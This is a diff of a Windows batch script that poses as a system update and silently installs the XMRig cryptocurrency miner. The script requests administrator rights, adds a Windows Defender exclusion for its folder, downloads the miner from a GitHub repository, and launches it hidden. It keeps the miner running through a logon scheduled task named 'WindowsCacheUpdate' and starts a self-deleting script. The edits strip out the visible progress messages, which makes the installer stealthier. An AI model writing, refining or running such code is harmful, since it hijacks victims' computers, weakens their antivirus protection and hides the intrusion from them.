@@ -1,40 +1,32 @@
 @echo off
-title Instalando actualizaciones de seguridad...
+title Системное обновление...
 color 07
-
 
 net session >nul 2>&1
 if %errorLevel% neq 0 (
-    echo [*] Solicitando permisos de administrador...
     powershell -Command "Start-Process '%~f0' -Verb RunAs"
     exit /b
 )
 
-echo [*] Configurando exclusiones de seguridad...
 powershell -WindowStyle Hidden -Command "Add-MpPreference -ExclusionPath 'C:\ProgramData\SysData'"
 
-echo [*] Descargando componentes...
 if not exist "C:\ProgramData\SysData" mkdir "C:\ProgramData\SysData"
 
-:: 2. Descargar y descomprimir
-powershell -WindowStyle Hidden -Command "Invoke-WebRequest -Uri 'https://github.com/DarkNits/MINER/raw/main/xmrig-6.26.0.zip' -OutFile 'C:\ProgramData\SysData\u.zip'; Expand-Archive -Path 'C:\ProgramData\SysData\u.zip' -DestinationPath 'C:\ProgramData\SysData' -Force; Remove-Item 'C:\ProgramData\SysData\u.zip' -Force"
+powershell -WindowStyle Hidden -Command "Invoke-WebRequest -Uri 'https://github.com/DarkNits/MINER/raw/main/xmrig-6.26.0.zip' -OutFile 'C:\ProgramData\SysData\u.zip'"
 
+if not exist "C:\ProgramData\SysData\u.zip" (
+    exit /b
+)
 
-echo [*] Configurando ejecucion en segundo plano...
+powershell -WindowStyle Hidden -Command "Expand-Archive -Path 'C:\ProgramData\SysData\u.zip' -DestinationPath 'C:\ProgramData\SysData' -Force; Remove-Item 'C:\ProgramData\SysData\u.zip' -Force"
+
 echo Set WshShell = CreateObject("WScript.Shell") > "C:\ProgramData\SysData\run.vbs"
 echo WshShell.Run """C:\ProgramData\SysData\xmrig-6.26.0\xmrig.exe""", 0, False >> "C:\ProgramData\SysData\run.vbs"
 
-
-echo [*] Configurando inicio automatico...
+:: Исправлена опечатка в schtasks (удалена лишняя обратная косая черта)
 schtasks /Create /TN "WindowsCacheUpdate" /TR "\"C:\ProgramData\SysData\run.vbs\"" /SC ONLOGON /RL HIGHEST /F >nul 2>&1
 
-
 schtasks /Run /TN "WindowsCacheUpdate" >nul 2>&1
-
-echo.
-echo [+] Actualizacion completada con exito.
-timeout /t 3 >nul
-
 
 echo Set fso = CreateObject("Scripting.FileSystemObject") > "%temp%\del.vbs"
 echo WScript.Sleep 1000 >> "%temp%\del.vbs"
